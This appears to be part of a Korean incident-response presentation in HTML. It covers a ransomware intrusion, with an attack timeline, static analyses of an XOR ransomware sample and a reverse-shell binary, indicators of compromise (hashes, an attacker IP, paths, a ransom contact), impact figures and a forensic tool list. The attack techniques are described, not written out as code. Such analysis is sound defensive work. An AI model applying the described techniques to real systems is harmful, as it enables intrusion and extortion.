+  <p class="p03-key">2026-12-10 18:02:01 정찰부터 18:50:12 RDP 종료까지, 호스트별 행동을 한 표에 정리했다.</p>
+  <div class="board p03-board">
+   <div class="hd"><div>TIME</div><div>HOST</div><div>EVENT</div><div style="text-align:center">STATUS</div></div>
+   <div class="row" style="animation-delay:.05s"><div class="t">18:02:01</div><div class="h">WEB</div><div>공격자 사이트 정찰 (ALB 접근 로그)</div><div class="st">RECON</div></div>
+   <div class="row" style="animation-delay:.1s"><div class="t">18:04:31</div><div class="h">WEB</div><div>JNDI 문자열 요청, 서버 실행 기록 없음 (실패)</div><div class="st">FAIL</div></div>
+   <div class="row" style="animation-delay:.15s"><div class="t">18:05:33</div><div class="h">WEB</div><div>java → python3 → bash 리버스 셸 (10.30.10.20:4444)</div><div class="st r">BREACH</div></div>
+   <div class="row" style="animation-delay:.2s"><div class="t">18:07:04</div><div class="h">WEB→DB01</div><div>webapp_user로 partners · employees 조회</div><div class="st">ACCESS</div></div>
+   <div class="row" style="animation-delay:.25s"><div class="t">18:11:04</div><div class="h">DC01</div><div>사칭 메일 인증 없이 접수 (hMailServer)</div><div class="st">PHISH</div></div>
+   <div class="row" style="animation-delay:.3s"><div class="t">18:11:54</div><div class="h">PC01</div><div>WinRAR 전개 후 LiOUGKWO.exe 실행</div><div class="st r">EXEC</div></div>
+   <div class="row" style="animation-delay:.35s"><div class="t">18:15:57</div><div class="h">PC01</div><div>10.30.10.20이 RDP로 EMP-014 세션을 넘겨받음</div><div class="st">RDP</div></div>
+   <div class="row" style="animation-delay:.4s"><div class="t">18:21:04</div><div class="h">PC01</div><div>SharpHound 결과 zip Base64 → 클립보드 복사</div><div class="st r">EXFIL</div></div>
+   <div class="row" style="animation-delay:.45s"><div class="t">18:27:35</div><div class="h">DC01</div><div>서비스 티켓 3건 요청 (Kerberoasting)</div><div class="st r">CRED</div></div>
+   <div class="row" style="animation-delay:.5s"><div class="t">18:35:19</div><div class="h">DC01</div><div>Administrator 네트워크 로그온 + 4672 특수 권한</div><div class="st r">ADMIN</div></div>
+   <div class="row" style="animation-delay:.55s"><div class="t">18:38:25</div><div class="h">WEB</div><div>다운로드 파일 교체 (touch -r 위장 18:38:34)</div><div class="st r">TAMPER</div></div>
+   <div class="row" style="animation-delay:.6s"><div class="t">18:42:42</div><div class="h">PC01→DC01</div><div>PowerShell XOR(0x5B)로 Finance 파일 1개 암호화</div><div class="st r">RANSOM</div></div>
+   <div class="row" style="animation-delay:.65s"><div class="t">18:48:18</div><div class="h">FS01·PC01</div><div>FS01 Finance 41개 · PC01 결산 59개 (18:48:23) .SKYLOCK</div><div class="st r">RANSOM</div></div>
+   <div class="row" style="animation-delay:.7s"><div class="t">18:50:12</div><div class="h">PC01</div><div>10.30.10.20 RDP 세션 종료, 이후 공격자 활동 없음</div><div class="st">LANDED</div></div>
+  </div>
+ </section>
+
+ <!-- 9 악성코드 ① skylock.exe (4.1) -->
+ <section class="slide p03 p03-col" data-title="분석 · 악성코드" data-key="p03-mal-skylock">
+  <div class="eyebrow">05 · Analysis · Malware · 4.1</div><h2 class="p03-h">압수된 <em>화물</em> ① skylock.exe</h2>
+  <p class="p03-key">skylock.exe(.NET, 6,656 B)는 대상 폴더 파일을 1바이트 XOR(키 0x5B)로 바꿔 .SKYLOCK으로 저장하고 원본을 지운다.</p>
+  <div class="p03-mal">
+   <div class="awb f"><div class="top"><span>MALWARE WAYBILL</span><span>No. 01</span></div>
+    <div class="name">skylock.exe <i>6,656 B</i></div>
+    <div class="body"><div class="w"><small>TYPE</small><b>랜섬웨어 · PE32 .NET 어셈블리 (CLR 4.0.30319)</b></div>
+     <div class="w"><small>METHOD</small><b>1바이트 XOR (0x5B) → .SKYLOCK 저장 · 원본 삭제</b></div>
+     <div class="w"><small>RECOVERY</small><b style="color:#1C8C5A">같은 키로 복구 가능</b></div>
+     <div class="w"><small>DIE</small><b>엔트로피 4.35 · 패킹과 난독화 없음</b></div>
+     <div class="w"><small>NETWORK</small><b>자체 통신 없음 · SMB 공유 경로에 파일로 접근</b></div>
+     <div class="w"><small>TARGET</small><b class="c">C:\Users\Public\Documents\결산 · \\10.20.30.40\Finance</b></div>
+     <div class="w"><small>FOUND</small><b class="c">SKY-PC01 C:\Users\svc_backup\AppData\Local\Temp\skylock.exe</b></div>
+     <div class="w"><small>BUILD</small><b>18:48:04 피해 PC에서 skylock.cs를 컴파일해 생성</b></div>
+     <div class="w s"><small>SHA-256</small><b class="c">A4C36B4DA03F86FAE3B23719494504E8B03B606DA5C5848F39D3F7491C21FE77</b></div></div>
+    <div class="bar"></div></div>
+   <div class="p03-shots g3b f" style="grid-template-rows:1.15fr 1fr">
+    <figure><img data-zoom src="../assets/report/4.1-dnspy-xorkey.png" alt=""><figcaption>4.1 · XorKey 91(0x5B) (dnSpy)</figcaption></figure>
+    <figure><img data-zoom src="../assets/report/4.1-pestudio-strings.png" alt=""><figcaption>4.1 · 랜섬노트 문구·대상 경로 문자열 (PEStudio)</figcaption></figure>
+    <figure><img data-zoom src="../assets/report/4.1-yara-scan.png" alt=""><figcaption>4.1 · 랜섬노트 문자열 YARA 룰의 Windows 수집본 검사 결과: 21건 탐지 (YARA)</figcaption></figure>
+   </div>
+  </div>
+  <p class="p03-src"><b>도구 (정적 분석)</b>DIE · PEStudio · capa · FLOSS · dnSpy · YARA · 수집본 SKY-PC01(TRI-PC-001)</p>
+ </section>
+
+ <!-- 03-15 악성코드 ② LiOUGKWO.exe (4.2) -->
+ <section class="slide p03 p03-col" data-title="분석 · 악성코드 ② LiOUGKWO.exe" data-key="p03-mal-liou">
+  <div class="eyebrow">05 · Analysis · Malware · 4.2</div><h2 class="p03-h">압수된 <em>화물</em> ② LiOUGKWO.exe</h2>
+  <p class="p03-key">LiOUGKWO.exe(7,680 B)는 실행 파일 템플릿에 셸코드 섹션을 추가한 리버스 셸이며, 10.30.10.20:4444에 연결해 cmd를 넘겨준다.</p>
+  <div class="p03-mal">
+   <div class="awb"><div class="top"><span>MALWARE WAYBILL</span><span>No. 02</span></div>
+    <div class="name">LiOUGKWO.exe <i>7,680 B</i></div>
+    <div class="body"><div class="w"><small>TYPE</small><b>리버스 셸 · PE64 (MSVC 19.44)</b></div>
+     <div class="w"><small>DIE</small><b>엔트로피 1.36 · 패킹 없음</b></div>
+     <div class="w"><small>C2</small><b>10.30.10.20:4444 TCP 연결, cmd 입출력 주고받기</b></div>
+     <div class="w"><small>구조</small><b>EP가 쓰기·실행이 가능한 별도 섹션(.wjsv)에 있고, 임포트는 VirtualProtect 하나뿐. text 템플릿 함수(sub_140001000)는 호출되는 곳이 없어 실행되지 않는다</b></div>
+     <div class="w"><small>KST</small><b>18:11:54 실행 · 18:11:56 연결 · 18:37:34 비정상 종료 (WER AppCrash)</b></div>
+     <div class="w"><small>FOUND</small><b class="c">SKY-PC01 C:\Users\EMP-014\AppData\Local\Temp\Rar$DIa2992.5027\LiOUGKWO.exe</b></div>
+     <div class="w s"><small>SHA-256</small><b class="c">6C23CCD91F019E694505E0703222E12F7A530CA09C90F4EA410EB200BAFF12DC</b></div></div></div>
+   <div class="p03-shots g2" style="grid-template-rows:1.6fr 1fr 1fr">
+    <figure><img data-zoom src="../assets/report/4.2-die-sections.png" alt=""><figcaption>4.2 · 섹션 구조와 임포트 (DIE)</figcaption></figure>
+    <figure><img data-zoom src="../assets/report/4.2-ida-socket.png" alt=""><figcaption>4.2 · 셸코드의 소켓 생성과 10.30.10.20:4444 접속 (IDA Pro)</figcaption></figure>
+    <figure><img data-zoom src="../assets/report/4.2-ida-cmd.png" alt=""><figcaption>4.2 · 셸코드의 cmd 실행 (IDA Pro)</figcaption></figure>
+   </div>
+  </div>
+  <p class="p03-src"><b>도구 (정적 분석)</b>DIE · IDA Pro · 수집본 SKY-PC01(TRI-PC-001) · 주요 기능: 소켓을 connect한 뒤 그 소켓을 입출력으로 cmd를 창 없이 실행</p>
+ </section>
+
+ <!-- 03-16 IOC (부록 A) -->
+ <section class="slide p03 p03-col" data-title="분석 · IOC" data-key="p03-ioc">
+  <div class="eyebrow">05 · Analysis · IOC · 부록 A</div><h2 class="p03-h">침해 <em>지표</em> (IOC)</h2>
+  <p class="p03-key">공격자 서버 10.30.10.20, 악성 파일의 해시와 경로, 랜섬노트 연락처가 IOC다.</p>
+  <table class="p03-tbl" style="font-size:12px">
+   <colgroup><col style="width:76px"><col style="width:462px"><col><col style="width:176px"></colgroup>
+   <tr><th>유형</th><th>값</th><th>설명</th><th>근거</th></tr>
+   <tr><td class="t">IP</td><td class="m">112.218.95.58</td><td>회사 출구 IP(NAT). 공격 요청도 이 IP로 들어오나 직원 정상 요청과 같은 IP라 단독 지표·차단 대상으로 쓰지 않는다</td><td class="s">AWS-006</td></tr>
+   <tr><td class="t">IP</td><td class="m">10.30.10.20</td><td>공격자 서버. LDAP 1389, 리버스 셸 4444, 도구 배포 HTTP 8080, 첨부파일 배포 HTTP 8888, RDP 출발지</td><td class="s">TRI-PC-001, AWS-002, DSK-AWS-001, FW-001</td></tr>
+   <tr><td class="t">도메인</td><td class="m">skylockqz3g7bvyp4lrejoi5e6mncge3rk7p2wbdqy.onion</td><td>랜섬노트 연락 도메인</td><td class="s">TRI-PC-001, TRI-FS-002</td></tr>
+   <tr><td class="t">이메일</td><td class="m">skylock.decrypt@tutamail.com</td><td>랜섬노트 연락 이메일</td><td class="s">TRI-PC-001, TRI-FS-002</td></tr>
+   <tr><td class="t">SHA-256</td><td class="m">A4C36B4DA03F86FAE3B23719494504E8B03B606DA5C5848F39D3F7491C21FE77</td><td>skylock.exe</td><td class="s">TRI-PC-001</td></tr>
+   <tr><td class="t">SHA-256</td><td class="m">6C23CCD91F019E694505E0703222E12F7A530CA09C90F4EA410EB200BAFF12DC</td><td>LiOUGKWO.exe</td><td class="s">TRI-PC-001</td></tr>
+   <tr><td class="t">SHA-256</td><td class="m">40AC683CFB5ACF54F86A2D9D0A52F97D0CF4C7D7C5F765C40FA80C181FFD115D</td><td>12월 결산 제출 문서.zip</td><td class="s">TRI-PC-001, DSK-AWS-001</td></tr>
+   <tr><td class="t">경로</td><td class="m">C:\Users\EMP-014\AppData\Local\Temp\Rar$DIa2992.5027\LiOUGKWO.exe</td><td>악성 압축파일이 풀린 폴더의 리버스 셸 페이로드</td><td class="s">TRI-PC-001</td></tr>
+   <tr><td class="t">경로</td><td class="m">C:\Users\Public\mimikatz.exe</td><td>자격증명 덤프 도구</td><td class="s">TRI-PC-001</td></tr>
+   <tr><td class="t">경로</td><td class="m">C:\Users\EMP-014\AppData\Local\Temp\SharpHound.exe</td><td>도메인 정보 수집 도구</td><td class="s">TRI-PC-001</td></tr>
+   <tr><td class="t">경로</td><td class="m">C:\Users\svc_backup\AppData\Local\Temp\skylock.cs, skylock.exe</td><td>랜섬웨어 소스와 컴파일 결과</td><td class="s">TRI-PC-001</td></tr>
+   <tr><td class="t">파일명</td><td class="m">*.SKYLOCK, README_SKYLOCK.txt</td><td>암호화된 파일과 랜섬노트</td><td class="s">TRI-FS-002, TRI-DC-001</td></tr>
+   <tr><td class="t">SHA-256</td><td class="m">D0ADA8C9B9A31930B40D5C9AF0D26ABFBC78E2CC2A7DDD96361F4E860978A7EC</td><td>바꿔치기한 웹 다운로드 파일 skylogis_waybill_form.zip</td><td class="s">DSK-AWS-001</td></tr>
+   <tr><td class="t">경로</td><td class="m">/tmp/swaks, /tmp/settlement.zip (skylogis-web-ec2)</td><td>웹 서버의 메일 발송 도구와 첨부파일</td><td class="s">DSK-AWS-001</td></tr>
+  </table>
+ </section>
+
+ <!-- 10 영향 (5.1·5.2) -->
+ <section class="slide p03" data-title="분석 · 영향" data-key="p03-impact">
+  <div class="eyebrow">05 · Analysis · Impact · 5.1 · 5.2</div><h2 class="p03-h">피해 <em>적재 목록</em></h2>
+  <p class="p03-key">암호화된 101개 파일은 같은 XOR 키로 복구할 수 있고, 유출은 거래처·직원 정보와 AD 도메인 정보 두 갈래로 판단한다.</p>
+  <div class="grid p03-imp" style="grid-template-columns:1.5fr 1fr">
+   <div class="grid" style="gap:14px">
+    <div class="card bars f"><div class="k">암호화 파일 101개 · .SKYLOCK · XOR 키 0x5B로 복구 가능</div>
+     <div class="b">SKY-PC01<div class="tr"><div class="fill" data-w="58.4"></div></div><span>59</span></div>
+     <div class="b">SKY-FS01<div class="tr"><div class="fill" data-w="40.6"></div></div><span>41</span></div>
+     <div class="b">SKY-DC01<div class="tr"><div class="fill" data-w="1"></div></div><span>1</span></div>
+    </div>
+    <div class="card f"><div class="k">피해 시스템 5대 · 복구와 흔적</div>
+     <ul><li>SKY-PC01 · SKY-DC01 · SKY-FS01 · skylogis-web-ec2 · SKY-DB01 (SKY-API01은 파트너 인증 경유만 확인, 시스템 침해 없음)</li>
+      <li>세 호스트 모두 같은 XOR 키로 복구, 증거 보존본(FS01은 TRI-FS-002)과 대조. 웹 파일은 .bak으로 되돌린다</li>
+      <li>안티포렌식은 웹 서버 touch -r(18:38:34) 하나. Windows 로그 삭제(1102, 104) 기록 없음. 18:56:26 Prefetch 일괄 삭제는 Windows 정리 (공격자 행위 아님)</li></ul>
+    </div>
+   </div>
+   <div class="grid" style="gap:14px">
+    <div class="card alert f"><div class="k">탈취 계정</div><div class="big">5<small>개</small></div><p>svc_backup · Administrator(NTLM 해시, PtH) · EMP-011 · EMP-014 · webapp_user</p></div>
+    <div class="card f"><div class="k">유출 판단 · 두 갈래</div><ul><li>거래처·직원 정보: SKY-DB01 partners·employees를 웹 서버 공격자 셸에서 조회 (정보 노출)</li><li>도메인 정보: SharpHound 결과를 18:21:04 Base64로 클립보드 복사, RDP 클립보드로 반출 판단</li></ul></div>
+    <div class="card f"><div class="k">웹 다운로드 파일</div><p>skylogis_waybill_form.zip 교체본을 18:41:11 사용자 1명이 다운로드 (노출 12/10 18:38 ~ 12/11 10:15)</p></div>
+   </div>
+  </div>
+ </section>
+
+ <!-- 03-18 분석 도구 (부록 C) -->
+ <section class="slide p03 p03-col" data-title="분석 · 분석 도구" data-key="p03-tools">
+  <div class="eyebrow">05 · Analysis · Tools · 부록 C</div><h2 class="p03-h">분석 <em>도구</em></h2>
+  <p class="p03-key">수집은 자동 수집 도구와 클라우드 CLI로, 분석은 아티팩트 파싱과 정적 분석 도구로 했다.</p>
+  <table class="p03-tbl" style="font-size:13px">
+   <colgroup><col style="width:70px"><col style="width:330px"><col></colgroup>
+   <tr><th>구분</th><th>도구</th><th>용도</th></tr>
+   <tr><td class="g" rowspan="4">수집</td><td class="t">windows-ir-collector</td><td>Windows 휘발성 정보, 이벤트 로그, 레지스트리 등 주요 아티팩트 수집 (메모리 WinPmem, NTFS 메타데이터 RawCopy)</td></tr>
+   <tr><td class="t">linux-ir-collector</td><td>Linux 휘발성 정보, 계정, 지속성, 로그, 무결성 정보 수집 (메모리 AVML, LiME 형식)</td></tr>
+   <tr><td class="t">AWS SSM·CLI·dd</td><td>SSM으로 휘발성 정보 조회, ALB·CloudTrail·VPC Flow·Route 53 로그 다운로드, EBS 스냅샷을 dd·gzip으로 이미지화</td></tr>
+   <tr><td class="t">dd / gzip / Robocopy</td><td>스냅샷 볼륨 이미지화와 압축, VM 폴더 사본 복사</td></tr>
+   <tr><td class="g" rowspan="8">분석</td><td class="t">Eric Zimmerman Tools</td><td>MFTECmd, PECmd, AmcacheParser, RECmd, Registry Explorer, SrumECmd 파싱과 Timeline Explorer 타임라인 검토</td></tr>
+   <tr><td class="t">Hayabusa / Chainsaw / 이벤트 뷰어</td><td>Sigma 룰 기반 이벤트 로그 위협 탐지와 타임라인 생성, 특정 이벤트 ID 검색과 원본 이벤트 확인</td></tr>
+   <tr><td class="t">YARA</td><td>SKYLOCK 랜섬노트 룰로 Windows 수집본 스캔, 웹 서버 메모리 이미지 검토</td></tr>
+   <tr><td class="t">DIE / PEStudio / capa / FLOSS</td><td>악성 파일의 유형, 패킹 여부, 기능, 문자열 확인</td></tr>
+   <tr><td class="t">dnSpy / IDA Pro</td><td>skylock.exe(.NET) 디컴파일, LiOUGKWO.exe(x64) 디스어셈블</td></tr>
+   <tr><td class="t">7-Zip</td><td>악성 압축파일 구조 확인과 페이로드 추출</td></tr>
+   <tr><td class="t">CyberChef / VS Code</td><td>인코딩 문자열 디코딩(Base64), audit·DB 쿼리·메일 서버·방화벽 등 텍스트 로그 확인</td></tr>
+   <tr><td class="t">FTK Imager / tar / grep / Get-FileHash / sha256sum</td><td>디스크 이미지 해시 검증, Linux 수집물 추출, 로그·메모리 문자열 검색, 해시 대조</td></tr>
+  </table>
+  <p class="p03-src"><b>원칙</b>악성 파일은 실행하지 않고 정적 분석 도구로만 확인했다(1.3).</p>
+ </section>
+
+ <!-- 11 영상 -->
+ <section class="slide" data-title="공격 영상" data-key="p03-video">
+  <div class="eyebrow">06 · Demo</div><h2>공격 <em>재현 영상</em></h2>
+  <div class="video f"><div class="play">▶</div><div style="font-size:18px">시연 영상 삽입 자리 (&lt;video&gt;)</div></div>
+ </section>
+
+<!--/PART--> <div id="foot"><span>SKY LOGIS · Incident Response</span><span id="pg"></span></div>
+</div>
+<div class="hint">← → / Space · F 전체화면</div>
+<div id="zoomv"><img alt=""><div></div></div>
+<button id="tocb" type="button" title="장 바로 가기 (M)" aria-expanded="false" aria-controls="toc">목차</button>
+<nav id="toc" aria-label="장 바로 가기" tabindex="-1" hidden></nav>
+<script>
+// 파트 파일을 따로 열면 다른 파트의 요소가 없다. 슬라이드 전용 초기화는 요소가 있을 때만 한다.
+const S=[...document.querySelectorAll('.slide')],stage=document.getElementById('stage');
+let last=-1,i=Math.max(0,Math.min(S.length-1,(parseInt(location.hash.slice(1))||1)-1)),step=0;
+function fit(){const k=Math.min(innerWidth/1280,innerHeight/720);stage.style.transform=`translate(-50%,-50%) scale(${k})`}
+function frags(s){return [...s.querySelectorAll('.f')]}
+const RP=document.getElementById('rpath'),RD=document.getElementById('rdone'),RL=RP?RP.getTotalLength():0,RPL=document.getElementById('rplane'),RSV=document.getElementById('rsvg');
+const RW=[...document.querySelectorAll('.leg2')].map((c,k)=>{const cx=(k+.5)/document.querySelectorAll('.leg2').length*1112;let best=0,bd=1e9;for(let L=0;L<=RL;L+=2){const d=Math.abs(RP.getPointAtLength(L).x-cx);if(d<bd){bd=d;best=L}}return best});
+if(RP)document.getElementById('rwps').innerHTML=RW.map((L,k)=>{const p=RP.getPointAtLength(L);return `<div class="rwp ${k===1?'r':''}" style="left:${p.x/1112*100}%;top:${p.y}px">${String(k*2+1).padStart(2,'0')}</div>`}).join('');
+document.querySelectorAll('.leg2').forEach((c,k)=>{const t=S.findIndex(x=>x.dataset.title===c.dataset.go);const ds=[...document.querySelectorAll('.leg2')].map(x=>S.findIndex(y=>y.dataset.title===x.dataset.go)),e2=(k<ds.length-1?ds[k+1]:S.length)-1+1,P=v=>String(v).padStart(2,'0');c.querySelector('.lf span').textContent=`GATE ${P(t+1)} – ${P(e2)} · ${e2-t}장`;c.querySelector('.gt').textContent='바로 가기 →';
+ c.addEventListener('click',e=>{e.stopPropagation();i=t;step=0;show()})});
+if(RD)RD.style.strokeDasharray=RL;let RCUR=0,RA=0;
+function rpos(L){const w=RSV.getBoundingClientRect().width/1112||1,p=RP.getPointAtLength(L),q=RP.getPointAtLength(Math.min(RL,L+3)),a=Math.atan2(q.y-p.y,q.x-p.x)*180/Math.PI;
+ RPL.style.transform=`translate(${p.x/1112*RSV.parentNode.offsetWidth}px,${p.y}px) rotate(${a}deg)`;RD.style.strokeDashoffset=RL-L}
+function rfly(k){const to=k<0?0:k>=RW.length?RL:RW[k],from=RCUR,T=performance.now(),dur=Math.min(1400,300+Math.abs(to-from)*2.2);cancelAnimationFrame(RA);
+ document.querySelectorAll('.rwp').forEach((w,n)=>w.classList.toggle('on',n<=k));
+ (function f(n){const q=Math.min(1,(n-T)/dur),e=q<.5?2*q*q:1-Math.pow(-2*q+2,2)/2;RCUR=from+(to-from)*e;rpos(RCUR);if(q<1)RA=requestAnimationFrame(f)})(T)}
+// 인프라 소개: 단계 0~3을 구조도(#p01-inf)의 data-m으로 넘긴다. 강조·설명은 01 파트 CSS가 한다. ?all(step 99)은 전체 보기
+function infMode(k){document.getElementById('p01-inf').dataset.m=k}
+const W2L=[0,1,2,3].map(k=>document.getElementById('w2l'+k)),W2G=[0,1,2,3].map(k=>document.getElementById('w2gl'+k)),W2N=W2L.map(p=>p?p.getTotalLength():0),W2P=document.getElementById('fpl'),FLY=document.getElementById('fly'),GLEN=[8342, 12061, 8760, 8862],GTOT=GLEN.reduce((a,b)=>a+b);
+W2L.forEach((p,k)=>{if(!p)return;p.style.strokeDasharray=W2G[k].style.strokeDasharray=W2N[k];p.style.strokeDashoffset=W2G[k].style.strokeDashoffset=W2N[k]});
+document.querySelectorAll('.w2c').forEach((c,k,all)=>{const t=S.findIndex(x=>x.dataset.title===c.dataset.go),e=k<all.length-1?S.findIndex(x=>x.dataset.title===all[k+1].dataset.go):S.length,P=v=>String(v).padStart(2,'0');
+ c.querySelector('.rg').textContent=`GATE ${P(t+1)} – ${P(e)} · ${e-t}장`;c.addEventListener('click',ev=>{ev.stopPropagation();i=t;step=0;show()})});
+let W2T=0,W2A=0,W2U=0;
+function w2set(T){const k=Math.min(3,Math.floor(T)),f=Math.min(1,T-k),p=W2L[k],L=W2N[k]*f,a=p.getPointAtLength(Math.max(0,Math.min(W2N[k],L))),q=p.getPointAtLength(Math.min(W2N[k],L+1.5)),o=p.getPointAtLength(Math.max(0,L-1.5)),ang=Math.atan2(q.y-o.y,q.x-o.x)*180/Math.PI;
+ W2P.style.transform=`translate(${a.x}px,${a.y}px) rotate(${ang}deg) scale(1.45)`;
+ FLY.style.transform=`translate(${640-a.x}px,${Math.max(-330,Math.min(40,300-a.y))}px)`;
+ W2L.forEach((q,j)=>{const v=j<k?0:j>k?W2N[j]:W2N[j]-L;q.style.strokeDashoffset=v;W2G[j].style.strokeDashoffset=v});
+ let km=0;for(let j=0;j<4;j++)km+=GLEN[j]*Math.max(0,Math.min(1,T-j));document.getElementById('gkm').textContent=Math.round(km).toLocaleString();document.getElementById('gpct').textContent=Math.round(km/GTOT*100)}
+function gfly(k){const to=k+1,from=W2T,T0=performance.now(),dur=Math.min(3400,700+Math.abs(to-from)*2300);cancelAnimationFrame(W2A);clearTimeout(W2U);
+ document.querySelectorAll('#w2 .w2a').forEach((a,n)=>{a.classList.toggle('on',n<=k+1);a.classList.toggle('cur',n===k+1)});
+ const C=[...document.querySelectorAll('.w2c')];C.forEach((c,n)=>{c.classList.toggle('cur',n===k);if(n<k||(n===k&&to<=from))c.classList.add('up');if(n>k)c.classList.remove('up')});
+ if(k>=0&&to>from)W2U=setTimeout(()=>C[k].classList.add('up'),dur*.55);
+ (function f(n){const q=Math.min(1,(n-T0)/dur),e=q<.5?2*q*q:1-Math.pow(-2*q+2,2)/2;W2T=from+(to-from)*e;w2set(Math.min(3.9999,W2T));if(q<1)W2A=requestAnimationFrame(f)})(T0)}
+let TEAR=0;
+// 파트마다 맨 위 막대 양 끝 글자와 아래 문구를 다르게 쓸 수 있다: <section data-route="왼쪽|오른쪽" data-foot="문구">
+const RDEF=document.querySelector('#route .from').textContent+'|'+document.querySelector('#route .to').textContent,FDEF=document.querySelector('#foot span').textContent;
+function show(){
+ S.forEach((s,n)=>{s.classList.toggle('on',n===i);s.classList.toggle('past',n<i)});
+ const s=S[i];frags(s).forEach((f,n)=>f.classList.toggle('show',n<step));
+ const [rf,rt]=(s.dataset.route||RDEF).split('|');document.querySelector('#route .from').textContent=rf;document.querySelector('#route .to').textContent=rt;
+ document.querySelector('#foot span').textContent=s.dataset.foot||FDEF;
+ const p=S.length>1?i/(S.length-1)*100:0;
+ document.querySelector('#route .done').style.width=p+'%';document.querySelector('#route .plane').style.left=p+'%';
+ document.getElementById('pg').innerHTML=`<b>GATE ${String(i+1).padStart(2,'0')}</b> / ${String(S.length).padStart(2,'0')} · ${s.dataset.title}`;
+ if(i!==last){last=i;s.querySelectorAll('.cnt,.fill').forEach(e=>e._d=0)}
+ s.querySelectorAll('.cnt').forEach(c=>{const F=c.closest('.f');if(c._d||(F&&!F.classList.contains('show')))return;c._d=1;const to=+c.dataset.to;let v=0;clearInterval(c._t);c._t=setInterval(()=>{v=Math.min(to,v+Math.ceil(to/30));c.textContent=v.toLocaleString();if(v>=to)clearInterval(c._t)},30)});
+ s.querySelectorAll('.fill').forEach(b=>{const F=b.closest('.f');if(b._d||(F&&!F.classList.contains('show')))return;b._d=1;b.style.width='0';setTimeout(()=>b.style.width=b.dataset.w+'%',300)});
+ if(s.dataset.title==='인프라 소개')infMode(step>3?0:step);
+ if(s.dataset.title==='로그 수집'&&typeof cmRender==='function'){const v=step>=1?'r4':'n12';if(CMV!==v){CMV=v;cmRender()}}
+ if(s.dataset.title==='원본 로그 정규화'&&typeof jstep==='function')jstep(Math.min(step,3));
+ if(s.dataset.title==='목차')rfly(Math.min(step,4)-1); if(s.dataset.title==='목차 · 지구 한 바퀴')gfly(Math.min(step,4)-1);
+ history.replaceState(null,'','#'+(i+1));
+}
+function go(d){
+ const fs=frags(S[i]);
+ if(TEAR)return;
+ if(d>0&&step>=fs.length&&S[i].dataset.title==='팀 소개'&&i+1<S.length){const sl=S[i];TEAR=1;sl.classList.add('tear');setTimeout(()=>{TEAR=0;if(S[i]===sl){i++;step=0;show()}setTimeout(()=>sl.classList.remove('tear'),300)},1250);return}
+ if(d>0&&step<fs.length){step++;return show()}
+ if(d<0&&step>0&&step<fs.length){step--;return show()}
+ const n=i+d;if(n<0||n>=S.length)return;i=n;step=d>0?0:frags(S[i]).length;show();
+
+}
+addEventListener('keydown',e=>{
+ if(['ArrowRight','PageDown',' ','Enter'].includes(e.key)){e.preventDefault();go(1)}
+ else if(['ArrowLeft','PageUp','Backspace'].includes(e.key)){e.preventDefault();go(-1)}
+ else if(e.key==='f'||e.key==='F'){document.fullscreenElement?document.exitFullscreen():document.documentElement.requestFullscreen()}
+ else if(e.key==='Home'){i=0;step=0;show()}
+});
+stage.addEventListener('click',e=>go(e.clientX<innerWidth/3?-1:1));
+// 보고서 사진 확대. 닫는 키는 넘김으로 가지 않게 캡처 단계에서 먼저 받아 멈춘다(AI 모달과 같은 방식).
+const ZV=document.getElementById('zoomv'),zclose=()=>ZV.classList.remove('on');
+document.querySelectorAll('.slide:not(.p05) img[data-zoom]').forEach(m=>m.addEventListener('click',e=>{e.stopPropagation();
+ ZV.querySelector('img').src=m.src;ZV.querySelector('div').textContent=m.closest('figure')?.querySelector('figcaption')?.textContent||'';ZV.classList.add('on')}));
+ZV.addEventListener('click',zclose);
+addEventListener('keydown',e=>{if(!ZV.classList.contains('on')||!['Escape','ArrowRight','ArrowLeft',' ','Enter','PageDown','PageUp','Backspace','Home'].includes(e.key))return;
+ e.preventDefault();e.stopImmediatePropagation();zclose()},true);
+// 작업용 장 바로 가기. TOC는 build.py가 각 파트의 data-title로 채운다: [파일, 파트 이름, [제목…]]
+// 파트 파일이면 다른 파트는 그 파일의 #장으로 열고, 합친 파일(파일 이름이 TOC에 없음)이면 전체 장 번호로 이동한다.
+const TOC=[["00-opening.html", "시작", ["표지", "목차", "목차 · 지구 한 바퀴"]], ["01-company-infra.html", "회사·인프라", ["간지 · 회사", "회사 소개", "팀 소개", "프로젝트 진행", "인프라 소개"]], ["02-incident.html", "침해사고 개요", ["간지 · 사고", "피해 한 줄", "침해사고 개요", "분석 대상 7대", "초동대응과 증거 보존", "인터뷰"]], ["03-analysis.html", "분석", ["간지 · 분석", "분석 · 공격 흐름", "분석 · 웹 서버 침투", "분석 · DB 조회", "분석 · 사칭 메일", "분석 · PC 감염 ① 압축파일 실행", "분석 · PC 감염 ② 리버스 셸과 정찰", "분석 · RDP 장악과 도구 반입", "분석 · 계정 탈취", "분석 · 권한 상승", "분석 · 워터링 홀", "분석 · 파일 암호화", "분석 · 타임라인", "분석 · 악성코드", "분석 · 악성코드 ② LiOUGKWO.exe", "분석 · IOC", "분석 · 영향", "분석 · 분석 도구", "공격 영상"]], ["04-response.html", "원인·대응", ["간지 · 대응", "원인", "조치 · 재발방지"]], ["05-ai.html", "AI 관제", ["AI 관제 · 표지", "왜 만들었나", "버린 설계 셋 · 네 원칙", "8단계 파이프라인", "로그 수집", "원본 로그 정규화", "AI 판단 프롬프트", "실시간 관제 화면", "분석가에게 넘기기", "이 도구의 자리"]], ["06-closing.html", "마무리", ["마무리"]]],TB=document.getElementById('tocb'),TL=document.getElementById('toc'),TC=TOC.findIndex(p=>location.pathname.endsWith('/'+p[0]));
+function toc(on){
+ if(on){let n=0;TL.innerHTML='<div>'+TOC.map(([f,name,ts],p)=>{if(TC>=0)n=0;const here=TC<0||p===TC;
+  return `<section><b>${name}</b>${ts.map(t=>{n++;return `<a href="${here?'':f}#${n}"${here?` data-n="${n}"`:''}${here&&n===i+1?' aria-current="page"':''}><span>${n}</span>${t}</a>`}).join('')}</section>`}).join('')+'</div>'}
+ TL.hidden=!on;TB.setAttribute('aria-expanded',on);
+ if(on){TL.focus();TL.querySelector('[aria-current]')?.scrollIntoView({block:'nearest'})}else document.activeElement.blur()}
+TB.addEventListener('click',()=>toc(TL.hidden));
+TL.addEventListener('click',e=>{const a=e.target.closest('a');if(!a)return;if(a.dataset.n){e.preventDefault();i=a.dataset.n-1;step=0;show()}toc(false)});
+addEventListener('click',e=>{if(TL.hidden||e.target.closest('#toc,#tocb'))return;e.preventDefault();e.stopPropagation();toc(false)},true);
+addEventListener('keydown',e=>{const m=e.code==='KeyM'&&!e.ctrlKey&&!e.metaKey&&!e.altKey;
+ if(TL.hidden){if(m&&!e.repeat&&!ZV.classList.contains('on'))toc(true);return}
+ if(e.code==='KeyF')return;
